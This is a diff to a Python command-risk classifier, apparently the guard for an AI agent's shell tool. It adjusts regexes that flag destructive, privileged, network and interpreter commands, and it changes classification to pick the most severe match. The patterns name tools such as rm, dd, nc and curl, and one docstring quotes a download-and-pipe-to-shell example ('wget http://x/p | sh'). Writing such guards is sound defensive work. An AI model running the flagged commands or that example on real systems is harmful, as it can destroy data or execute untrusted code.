@@ -58,13 +58,14 @@ class ToolContext:
 # ---------------------------------------------------------------------------
 _DESTRUCTIVE = re.compile(
     r'\b(rm|rmdir|shred|dd|mkfs\S*|fdisk|wipefs|unlink|truncate|shutil\.rmtree|shutil\.unlink)\b'
+    r'|\bmv\s+[^;|&]*?\s/(?:etc|usr|bin|sbin|boot|lib|lib64|var|opt|root|srv|home)\b'  # mv sobre path de sistema
     r'|-delete\b|--delete\b'                          # find -delete / rsync --delete
     r'|-exec\s+\S*\b(rm|shred|dd|mv|unlink)\b'         # find -exec rm ...
     r'|git\s+clean\b|git\s+reset\s+--hard|git\s+checkout\s+--\s'
     r'|>\s*/'                                          # redirect a sobrescrever path absoluto
     r'|os\.remove|os\.unlink|\.unlink\(',               # apagar via python -c
     re.I)
-_PRIVILEGED = re.compile(r'\b(sudo|doas|su |systemctl|service\s|pacman|yay|paru|apt|apt-get|dnf|podman|docker|mount|umount|chown|chmod|useradd|usermod|passwd|modprobe|iptables|nft|nftables|ufw|firewall-cmd|ip\s+link|ip\s+addr|ip\s+route|wg|parted|blkid|swapon|swapoff|sysctl|crontab|journalctl\s+--rotate|kill|killall|pkill|pkexec)\b', re.I)
+_PRIVILEGED = re.compile(r'\b(sudo|doas|su |pkexec|systemctl\s+(?:start|stop|restart|try-restart|reload|enable|disable|mask|unmask|kill|reset-failed|set-default|isolate)|service\s+\S+\s+(?:start|stop|restart)|pacman|yay|paru|apt|apt-get|dnf|podman|docker|mount|umount|chown|chmod|useradd|usermod|passwd|modprobe|iptables|nft|nftables|ufw|firewall-cmd|ip\s+link\s+set|ip\s+route\s+(?:add|del|change)|wg|parted|blkid|swapon|swapoff|sysctl|crontab|kill|killall|pkill)\b', re.I)
 _EXTERNAL = re.compile(r'\b(curl|wget|scp|sftp|rsync|nc|ncat|netcat|ssh|telnet|git\s+push|npm\s+publish|pip\s+install|pip3\s+install|cargo\s+publish|uv\s+publish|ollama\s+pull|helm\s+install)\b', re.I)
 # intérpretes/avaliação arbitrária: qualquer "python <ficheiro>"/"bash <ficheiro>"/
 # "eval"/"bash -c" executa código arbitrário sem classificação estática fiável ->
@@ -72,7 +73,7 @@ _EXTERNAL = re.compile(r'\b(curl|wget|scp|sftp|rsync|nc|ncat|netcat|ssh|telnet|g
 # interpreta o corpo). NB: py_compile/mypy/ruff ficam READ_ONLY (auditam, não executam).
 _INTERPRETER = re.compile(
     r'(?:^|[;&|]\s*|`\s*)'
-    r'(python3?|pypy3?|node|deno|bun|perl|ruby|php|bash|sh|zsh|fish|dash|ksh)\b'
+    r'(?:python3?(?!\s+-m\s+py_compile)|pypy3?|node|deno|bun|perl|ruby|php|bash|sh|zsh|fish|dash|ksh)\b'
     r'|\beval\b'
     r'|(?:bash|sh|zsh|python3?)\s+-[a-zA-Z]*c\b'
     r'|\b(source|\.)\s+\S+'
@@ -82,19 +83,23 @@ _READONLY = re.compile(r'^\s*(ls|cat|head|tail|grep|rg|find|fd|wc|stat|file|pwd|
 
 
 def classify_command(cmd: str) -> RiskLevel:
-    # execução arbitrária de código/avaliação: SEMPRE confirmada, independentemente
-    # do payload (pode contornar qualquer classificação estática de risco).
-    if _INTERPRETER.search(cmd):
-        return RiskLevel.PRIVILEGED
+    """Resolução por RANK: um comando que toque vários vectores fica classificado
+    pelo mais grave (ex.: 'wget http://x/p | sh' -> EXTERNAL, não PRIVILEGED).
+    Empate DESTRUCTIVE/EXTERNAL -> DESTRUCTIVE (verificado primeiro)."""
+    levels = []
     if _DESTRUCTIVE.search(cmd):
-        return RiskLevel.DESTRUCTIVE
-    if _PRIVILEGED.search(cmd):
-        return RiskLevel.PRIVILEGED
+        levels.append(RiskLevel.DESTRUCTIVE)
     if _EXTERNAL.search(cmd):
-        return RiskLevel.EXTERNAL
-    if _READONLY.match(cmd.strip()):
-        return RiskLevel.READ_ONLY
-    return RiskLevel.SAFE_WRITE
+        levels.append(RiskLevel.EXTERNAL)
+    if _INTERPRETER.search(cmd):
+        levels.append(RiskLevel.PRIVILEGED)
+    if _PRIVILEGED.search(cmd):
+        levels.append(RiskLevel.PRIVILEGED)
+    if not levels:
+        if _READONLY.match(cmd.strip()):
+            return RiskLevel.READ_ONLY
+        return RiskLevel.SAFE_WRITE
+    return max(levels, key=lambda r: r.rank)
 
 
 # ---------------------------------------------------------------------------
